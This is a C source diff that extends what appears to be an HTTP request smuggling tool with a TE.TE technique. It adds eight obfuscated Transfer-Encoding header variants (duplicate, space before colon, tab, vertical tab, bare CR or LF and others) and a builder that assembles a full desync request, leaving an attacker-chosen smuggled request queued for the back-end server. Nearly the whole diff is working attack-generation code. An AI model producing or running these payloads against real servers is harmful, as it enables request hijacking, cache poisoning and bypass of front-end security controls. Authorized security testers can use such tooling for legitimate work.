@@ -43,6 +43,25 @@ rh_err rh_smuggle_parse_technique(const char *name, rh_smuggle_technique *out)
         *out = RH_SMUGGLE_CL_CL;
         return RH_OK;
     }
+    if (strcmp(name, "te.te") == 0 || strcmp(name, "TE.TE") == 0)
+    {
+        *out = RH_SMUGGLE_TE_TE;
+        return RH_OK;
+    }
+    return RH_ERR_PARSE;
+}
+
+rh_err rh_smuggle_parse_obfs(const char *name, rh_te_obfs *out)
+{
+    if (!name || !out) return RH_ERR_INVAL;
+    if (strcmp(name, "dupe") == 0)          { *out = RH_TE_OBFS_DUPE;          return RH_OK; }
+    if (strcmp(name, "space-colon") == 0)   { *out = RH_TE_OBFS_SPACE_COLON;   return RH_OK; }
+    if (strcmp(name, "tab") == 0)           { *out = RH_TE_OBFS_TAB_VALUE;     return RH_OK; }
+    if (strcmp(name, "leading-space") == 0) { *out = RH_TE_OBFS_LEADING_SPACE; return RH_OK; }
+    if (strcmp(name, "vert-tab") == 0)      { *out = RH_TE_OBFS_VERT_TAB;      return RH_OK; }
+    if (strcmp(name, "bad-value") == 0)     { *out = RH_TE_OBFS_BAD_VALUE;     return RH_OK; }
+    if (strcmp(name, "nl") == 0)            { *out = RH_TE_OBFS_NL_VALUE;      return RH_OK; }
+    if (strcmp(name, "cr") == 0)            { *out = RH_TE_OBFS_CR_VALUE;      return RH_OK; }
     return RH_ERR_PARSE;
 }
 
@@ -145,7 +164,72 @@ static rh_err build_cl_cl(const char *host_header, const char *path, const char 
     return RH_OK;
 }
 
-rh_err rh_smuggle_build(rh_smuggle_technique technique, const char *host_header, const char *path, const char *smuggled, long cl1_override, long cl2_override, rh_buf *out)
+/*
+ * Appends the obfuscated Transfer-Encoding header line (terminated with CRLF) for the given
+ * variant. Each one is designed so a strict parser treats it as a valid "chunked" TE while a
+ * lenient-but-different parser either misreads the value or doesn't see a TE header at all - the
+ * disagreement is the whole point. The header name/value bytes are written verbatim (CR/LF/tab
+ * included where the variant calls for it), per the project's "send exactly these bytes" rule.
+ */
+static rh_err append_obfs_te(rh_buf *out, rh_te_obfs obfs)
+{
+    switch (obfs)
+    {
+        case RH_TE_OBFS_DUPE:          RH_APPEND_LIT(out, "Transfer-Encoding: x\r\n");          break;
+        case RH_TE_OBFS_SPACE_COLON:   RH_APPEND_LIT(out, "Transfer-Encoding : chunked\r\n");   break;
+        case RH_TE_OBFS_TAB_VALUE:     RH_APPEND_LIT(out, "Transfer-Encoding:\tchunked\r\n");    break;
+        case RH_TE_OBFS_LEADING_SPACE: RH_APPEND_LIT(out, " Transfer-Encoding: chunked\r\n");    break;
+        case RH_TE_OBFS_VERT_TAB:      RH_APPEND_LIT(out, "Transfer-Encoding:\x0bchunked\r\n");  break;
+        case RH_TE_OBFS_BAD_VALUE:     RH_APPEND_LIT(out, "Transfer-Encoding: chunkedX\r\n");    break;
+        case RH_TE_OBFS_NL_VALUE:      RH_APPEND_LIT(out, "Transfer-Encoding:\nchunked\r\n");    break;
+        case RH_TE_OBFS_CR_VALUE:      RH_APPEND_LIT(out, "Transfer-Encoding:\rchunked\r\n");    break;
+        default:                       return RH_ERR_INVAL;
+    }
+    return RH_OK;
+}
+
+/*
+ * TE.TE: both front-end and back-end prefer Transfer-Encoding over Content-Length - so the only
+ * way to desync them is to make exactly ONE of them fail to parse the TE header and fall back to
+ * the (short) Content-Length. We send a clean "Transfer-Encoding: chunked" AND an obfuscated TE
+ * header: the end that honors the obfuscated line reads the whole chunked body; the end that
+ * chokes on it degrades to Content-Length and reads only the chunk-size line, leaving
+ * "{smuggled}\r\n0\r\n\r\n" dangling as the next request - exactly the TE.CL shape, hence the same
+ * default Content-Length (just enough to consume the "{hex_len}\r\n" chunk-size line).
+ */
+static rh_err build_te_te(const char *host_header, const char *path, const char *smuggled,
+                        long cl1_override, rh_te_obfs obfs, rh_buf *out)
+{
+    char hex_len[32];
+    int hn = snprintf(hex_len, sizeof(hex_len), "%zx", strlen(smuggled));
+    if (hn < 0 || (size_t)hn >= sizeof(hex_len)) return RH_ERR_INVAL;
+
+    unsigned long long cl = cl1_override >= 0 ? (unsigned long long)cl1_override
+                                            : (unsigned long long)hn+2;
+
+    RH_APPEND_LIT(out, "POST ");
+    RH_APPEND_STR(out, path);
+    RH_APPEND_LIT(out, " HTTP/1.1\r\nHost: ");
+    RH_APPEND_STR(out, host_header);
+    RH_APPEND_LIT(out, "\r\nContent-Length: ");
+
+    rh_err e = append_uint(out, cl);
+    if (e != RH_OK) return e;
+
+    RH_APPEND_LIT(out, "\r\nTransfer-Encoding: chunked\r\n");
+    e = append_obfs_te(out, obfs);
+    if (e != RH_OK) return e;
+
+    RH_APPEND_LIT(out, "\r\n");
+    RH_APPEND_STR(out, hex_len);
+    RH_APPEND_LIT(out, "\r\n");
+    RH_APPEND_STR(out, smuggled);
+    RH_APPEND_LIT(out, "\r\n0\r\n\r\n");
+
+    return RH_OK;
+}
+
+rh_err rh_smuggle_build(rh_smuggle_technique technique, const char *host_header, const char *path, const char *smuggled, long cl1_override, long cl2_override, rh_te_obfs obfs, rh_buf *out)
 {
     if (!host_header || !path || !smuggled || !*smuggled || !out) return RH_ERR_INVAL;
 
@@ -162,6 +246,9 @@ rh_err rh_smuggle_build(rh_smuggle_technique technique, const char *host_header,
             break;
         case RH_SMUGGLE_CL_CL:
             e = build_cl_cl(host_header, path, smuggled, cl1_override, cl2_override, out);
+            break;
+        case RH_SMUGGLE_TE_TE:
+            e = build_te_te(host_header, path, smuggled, cl1_override, obfs, out);
             break;
         default:
             e = RH_ERR_INVAL;
